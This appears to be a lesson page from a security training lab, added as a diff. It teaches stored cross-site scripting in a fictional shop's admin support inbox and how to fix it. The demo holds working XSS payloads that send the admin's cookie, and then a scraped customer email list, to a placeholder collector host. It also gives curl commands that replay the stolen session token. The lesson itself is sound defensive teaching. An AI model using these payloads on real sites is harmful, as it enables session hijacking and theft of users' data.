@@ -1,0 +1,155 @@
+---
+id: xss-cookie-theft
+category: A03
+vulnerability: Cross-site scripting
+title: A support message that steals the admin's session
+target: shop
+entry: support
+modes: vulnerable, naive, fixed
+order: 130
+cwe: CWE-79
+cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
+source: shop/src/variants/xss-cookie-theft
+---
+
+## What
+
+Anyone can write to Nordvik's support: a topic, an order number and a message. The messages land in
+the back office's **Support inbox**, and the shop's admin reads them there, signed in. The inbox writes
+each message into the page exactly as it was typed, and the admin's session cookie can be read by
+script.
+
+So a message is a script that runs **in the admin's browser, as the admin**. Its first goal is the
+session cookie: send it to the attacker, who puts it in their own requests and is signed in as the
+admin, with no password. This is stored cross-site scripting used for **session hijacking**.
+
+## Demo
+
+The victim here is not you. The shop's admin is played by the **victim bot**: a headless browser in the
+lab with its own cookies, which signs in as `admin` and opens the Support inbox when you press Run. The
+Victim pane is the attacker, an ordinary visitor on the Contact support page.
+
+**1. Vulnerable.** Write to support with this message (any topic, no order number). It sends
+`document.cookie` to the attacker's collector, `{{collector}}`:
+
+```victim
+<img src=x onerror="new Image().src='//{{collector}}/c?'+document.cookie">
+```
+
+The shop thanks you for the message. Now the admin reads the inbox:
+
+```victim-bot
+admin-reads-support
+```
+
+The admin saw a message with a broken image and nothing else. The collector saw the request the image's
+`onerror` made, with the admin's cookie in it:
+
+```attacker-terminal
+tail -n 3 ~/collector.log
+```
+
+Take the session token from the log:
+
+```attacker-terminal
+sid=$(grep -o 'nordvik_session=[0-9a-f]*' ~/collector.log | tail -1 | cut -d= -f2); echo "$sid"
+```
+
+And send it as your own cookie. The back office greets you as the admin:
+
+```attacker-terminal
+curl -s -b "nordvik_session=$sid" http://shop:3000/v/xss-cookie-theft/vulnerable/admin | grep -o 'Welcome back, [^<]*'
+```
+
+**2. Naive fix.** Switch to *Naive fix* (press `2`). The naive fix marks the session cookie `HttpOnly`,
+so `document.cookie` no longer shows it. Post the same message and have the admin read it:
+
+```victim
+<img src=x onerror="new Image().src='//{{collector}}/c?'+document.cookie">
+```
+
+```victim-bot
+admin-reads-support
+```
+
+```attacker-terminal
+tail -n 3 ~/collector.log
+```
+
+The request still arrives, so the script still ran, but it ends in an empty `c?`: there was no cookie to
+read. The attacker does not need it. The script runs in the admin's page, so every request it makes
+carries the admin's cookie anyway. This message reads the back office's Customers page **as the admin**
+and sends every email address on it to the collector:
+
+```victim
+<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//{{collector}}/c',t.match(/[\w.]+@nordvik\.example/g).join(' ')))">
+```
+
+```victim-bot
+admin-reads-support
+```
+
+```attacker-terminal
+tail -n 3 ~/collector.log
+```
+
+The last line is a `POST /c` with the customer list: `admin@nordvik.example erik.lund@nordvik.example …`.
+
+**3. Fixed.** Switch to *Fixed* (press `3`) and repeat both messages. Sign in as `admin` in the Victim
+pane and open the Support inbox: the messages, including the ones posted in the other modes, show as
+text. Run the admin again: nothing new reaches the collector. Reset the shop to remove the posted
+messages.
+
+## Why
+
+`vulnerable.ts` writes a message into the inbox unencoded and hands out a cookie that scripts can read:
+
+```ts
+supportRouter(deps, (b) => new Safe(b), {
+cookie: { httpOnly: false },
+```
+
+- `new Safe(b)` says "this is already markup". A support message is text from anyone on the internet,
+  and it is shown to the most privileged user the shop has.
+- `httpOnly: false` lets `document.cookie` read the session token. Once the token leaves the browser,
+  the attacker is the admin until the session ends; the password never mattered.
+- The naive fix keeps `(b) => new Safe(b)` and only sets `httpOnly: true`. That stops the cookie from
+  being **read**. It does not stop the script from **running**, and a script in the page is the user:
+  `fetch('customers')` is a same-origin request that carries the admin's cookie, and the response comes
+  back to the script.
+- The attacker never had to reach the back office. The admin's browser did the work.
+
+## Fix
+
+`fixed.ts` encodes the message, keeps the cookie `HttpOnly` and sends a strict policy:
+
+```ts
+supportRouter(deps, (b) => html`${b}`, {
+cookie: { httpOnly: true },
+csp: strictCsp(presenterOrigin),
+```
+
+- **Encode at output.** `` html`${b}` `` escapes the message, so `<img …>` is text in the inbox and no
+  handler exists to run. This is the fix: the script never starts.
+- **`HttpOnly` limits the damage, it does not stop the XSS.** It keeps the session token out of reach,
+  which is worth having, but a script running in the page can still act as the user. Keep it on, and
+  don't count it as the fix.
+- **`SameSite` does not help here.** It stops other sites from sending the cookie; these requests come
+  from the shop's own page, so they are same-site and carry it.
+- **Defence in depth: a Content-Security-Policy.** `script-src 'self'` blocks inline handlers such as
+  `onerror`, and `connect-src 'self'` and `img-src 'self'` stop a request to the collector, even if an
+  output is missed some day.
+
+The diff below is the real change between the vulnerable and the fixed code:
+
+## Recap
+
+- Stored XSS in an admin page is the worst kind: the attacker's text runs with the highest privileges
+  the application has.
+- Stealing the session cookie is only the easiest use of XSS. Without the cookie the script still acts
+  as the user, from inside the page.
+- `HttpOnly` stops the theft of the cookie, not the attack. `SameSite` stops cross-site requests, not
+  same-site ones. Encoding the output stops the script.
+- Encode every value where it is written, and back it up with a strict Content-Security-Policy.
+- Weakness: [CWE-79: Improper Neutralization of Input During Web Page Generation](https://cwe.mitre.org/data/definitions/79.html).
+- Further reading: the [OWASP Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html).
